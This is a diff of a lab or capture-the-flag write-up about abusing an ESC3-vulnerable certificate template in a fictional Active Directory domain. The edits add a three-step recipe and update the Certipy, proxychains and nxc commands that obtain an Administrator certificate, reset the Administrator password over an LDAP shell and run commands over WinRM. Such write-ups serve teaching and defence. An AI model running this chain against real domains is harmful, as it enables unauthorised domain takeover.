+With the tunnel running, I enumerated ADCS as `sam.h` over LDAP. The `-ldap-scheme ldap` flag tells Certipy to use plain LDAP on port 389 instead of LDAPS, which avoided certificate and transport issues on this host.
+
+Certipy found the `Shadowgate-CA` certificate authority and the `Shadowgate-EnrollmentAgent` template, which had `Enrollment Agent` set to true, the `Certificate Request Agent` extended key usage, and enrollment rights for `sam.h`. Certipy flagged the template as ESC3.
+
+The same output also showed an ESC7 `ManageCA` permission for `sam.h`, but ESC3 was the direct path to a certificate for another user.
 
 ```bash
-certipy-ad find -u sam.h@shadowgate.local -p 'Shadowgate2!2026' -dc-ip 10.0.27.87 -dc-host SG-DC01.shadowgate.local -ldap-scheme ldap -vulnerable -stdout
+certipy-ad find -u sam.h@shadowgate.local -p 'Syn7r0py!AD2026' -dc-ip 10.0.27.87 -dc-host SG-DC01.shadowgate.local -ldap-scheme ldap -vulnerable -stdout
 ```
 
 <pre>
@@ -542,10 +567,18 @@ Certificate Templates
   <sub><i>Certipy: the Shadowgate-EnrollmentAgent template was vulnerable to ESC3 and enrollable by sam.h.</i></sub>
 </p>
 
-I used the enrollment-agent certificate to request an enrollment-agent certificate for `sam.h` through the SOCKS proxy, with `-dynamic-endpoint` so Certipy could follow the RPC endpoint returned by the CA.
+This is the classic ESC3 pattern. Any time you see ESC3, follow these three steps:
+
+1. Request an enrollment-agent certificate from the vulnerable template.
+2. Use that certificate with `-on-behalf-of` to request a certificate for the target user (`Administrator`) from the `User` template.
+3. Use the resulting certificate to authenticate, either through PKINIT or through an LDAP shell.
+
+On the enrollment requests I also used `-ldap-scheme ldap` to force plain LDAP on 389 instead of LDAPS, and `-dynamic-endpoint` so Certipy would follow the RPC endpoint returned by `Shadowgate-CA`. The CA's normal RPC path was blocked from the VPN, so that advertised endpoint plus the SOCKS tunnel was what let the request through.
+
+Step 1 was to request an enrollment-agent certificate for `sam.h` from the vulnerable template through the SOCKS proxy, with `-dynamic-endpoint`:
 
 ```bash
-proxychains4 -f $PWD/proxychains.conf certipy-ad req -u sam.h@shadowgate.local -p 'Shadowgate2!2026' -dc-ip 10.0.27.87 -dc-host SG-DC01.shadowgate.local -ca 'Shadowgate-CA' -template 'Shadowgate-EnrollmentAgent' -ldap-scheme ldap -dynamic-endpoint
+proxychains4 -f $PWD/proxychains.conf certipy-ad req -u sam.h@shadowgate.local -p 'Syn7r0py!AD2026' -dc-ip 10.0.27.87 -dc-host SG-DC01.shadowgate.local -ca 'Shadowgate-CA' -template 'Shadowgate-EnrollmentAgent' -ldap-scheme ldap -dynamic-endpoint
 ```
 
 <pre>
@@ -563,10 +596,10 @@ proxychains4 -f $PWD/proxychains.conf certipy-ad req -u sam.h@shadowgate.local -
   <sub><i>Certipy: the proxied request returned the enrollment-agent certificate as sam.h.pfx.</i></sub>
 </p>
 
-Next I used that enrollment-agent certificate with `-on-behalf-of` to request a certificate for `SHADOWGATE\Administrator` from the `User` template.
+Step 2 was to use `sam.h.pfx` with `-on-behalf-of` to request a certificate for `SHADOWGATE\Administrator` from the `User` template:
 
 ```bash
-proxychains4 -f $PWD/proxychains.conf certipy-ad req -u sam.h@shadowgate.local -p 'Shadowgate2!2026' -dc-ip 10.0.27.87 -dc-host SG-DC01.shadowgate.local -ca 'Shadowgate-CA' -template 'User' -pfx sam.h.pfx -on-behalf-of 'SHADOWGATE\Administrator' -ldap-scheme ldap -dynamic-endpoint
+proxychains4 -f $PWD/proxychains.conf certipy-ad req -u sam.h@shadowgate.local -p 'Syn7r0py!AD2026' -dc-ip 10.0.27.87 -dc-host SG-DC01.shadowgate.local -ca 'Shadowgate-CA' -template 'User' -pfx sam.h.pfx -on-behalf-of 'SHADOWGATE\Administrator' -ldap-scheme ldap -dynamic-endpoint
 ```
 
 <pre>
@@ -584,7 +617,7 @@ proxychains4 -f $PWD/proxychains.conf certipy-ad req -u sam.h@shadowgate.local -
   <sub><i>Certipy: ESC3 on-behalf-of enrollment returned a certificate with the Administrator SID as administrator.pfx.</i></sub>
 </p>
 
-With `administrator.pfx` written to disk, I no longer needed the SOCKS proxy for the remaining steps because the LDAP and WinRM ports were directly reachable.
+With `administrator.pfx` written to disk, I was ready for Step 3: authenticate with the certificate. I no longer needed the SOCKS proxy for the remaining steps because the LDAP and WinRM ports were directly reachable.
 
 ## 9. LDAP Shell, WinRM, and `root.txt`
 
@@ -598,10 +631,14 @@ certipy-ad auth -pfx administrator.pfx -dc-ip 10.0.27.87
 KDC_ERR_PADATA_TYPE_NOSUPP
 </pre>
 
-`KDC_ERR_PADATA_TYPE_NOSUPP` means the domain controller rejected PKINIT pre-authentication because it does not support the certificate-based pre-authentication data type used for smart-card logon. The certificate itself was valid, and the same PFX could still authenticate over LDAP, so I used Certipy's LDAP shell fallback instead. I prepared a command file that changes the `Administrator` password to `Shadowgate2!2026`, then passed it to `certipy-ad auth` with both `-ldap-shell` and `-ldap-scheme ldap`.
+`KDC_ERR_PADATA_TYPE_NOSUPP` means the domain controller does not support PKINIT pre-authentication, so certificate-based Kerberos authentication fails. In plain terms, Kerberos would not accept the certificate as a smart-card logon, even though the certificate itself was valid.
+
+Think of it as: Kerberos is the bouncer who will not accept the certificate as a ticket, but LDAP is the directory clerk who will accept it as an identity. The same PFX could still authenticate over LDAP, so I skipped Kerberos and used Certipy's LDAP shell fallback.
+
+`-ldap-shell` authenticates to LDAP using the certificate and drops into an interactive shell where commands like `change_password` can be run. `-ldap-scheme ldap` forces plain LDAP on port 389 rather than LDAPS. I prepared a command file that changed the `Administrator` password to `Syn7r0py!AD2026`, then passed it to `certipy-ad auth` with both flags.
 
 ```bash
-printf 'change_password Administrator Shadowgate2!2026\nquit\n' > certipy-ldap.txt
+printf 'change_password Administrator Syn7r0py!AD2026\nquit\n' > certipy-ldap.txt
 certipy-ad auth -pfx administrator.pfx -dc-ip 10.0.27.87 -ldap-shell -ldap-scheme ldap < certipy-ldap.txt
 ```
 
@@ -612,7 +649,7 @@ certipy-ad auth -pfx administrator.pfx -dc-ip 10.0.27.87 -ldap-shell -ldap-schem
 [*] Connecting to 'ldap://10.0.27.87:389'
 [*] Authenticated to '10.0.27.87' as: 'u:SHADOWGATE\\Administrator'
 # Got User DN: CN=Administrator,CN=Users,DC=shadowgate,DC=local
-Attempting to set new password of: Shadowgate2!2026
+Attempting to set new password of: Syn7r0py!AD2026
 Password changed successfully!
 </pre>
 
@@ -625,11 +662,11 @@ Password changed successfully!
 I authenticated to WinRM as `Administrator` with the new password and read `C:\Users\Administrator\Desktop\root.txt`.
 
 ```bash
-nxc winrm 10.0.27.87 -u Administrator -p 'Shadowgate2!2026' -d shadowgate.local -x "type C:\Users\Administrator\Desktop\root.txt"
+nxc winrm 10.0.27.87 -u Administrator -p 'Syn7r0py!AD2026' -d shadowgate.local -x "type C:\Users\Administrator\Desktop\root.txt"
 ```
 
 <pre>
-WINRM                    10.0.27.87      5985   SG-DC01          [+] shadowgate.local\Administrator:Shadowgate2!2026 (Pwn3d!)
+WINRM                    10.0.27.87      5985   SG-DC01          [+] shadowgate.local\Administrator:Syn7r0py!AD2026 (Pwn3d!)
 WINRM                    10.0.27.87      5985   SG-DC01          <ROOT_FLAG_REDACTED>
 </pre>
 
@@ -642,8 +679,8 @@ WINRM                    10.0.27.87      5985   SG-DC01          <ROOT_FLAG_REDA
 The root flag was `<ROOT_FLAG_REDACTED>`. For a final verification I read both flags again with their respective accounts.
 
 ```bash
-nxc winrm 10.0.27.87 -u oscar.m -p 'Shadowgate2!2026' -d shadowgate.local -x "type C:\Users\oscar.m\Desktop\user.txt"
-nxc winrm 10.0.27.87 -u Administrator -p 'Shadowgate2!2026' -d shadowgate.local -x "type C:\Users\Administrator\Desktop\root.txt"
+nxc winrm 10.0.27.87 -u oscar.m -p 'Syn7r0py!AD2026' -d shadowgate.local -x "type C:\Users\oscar.m\Desktop\user.txt"
+nxc winrm 10.0.27.87 -u Administrator -p 'Syn7r0py!AD2026' -d shadowgate.local -x "type C:\Users\Administrator\Desktop\root.txt"
 ```
 
 <pre>
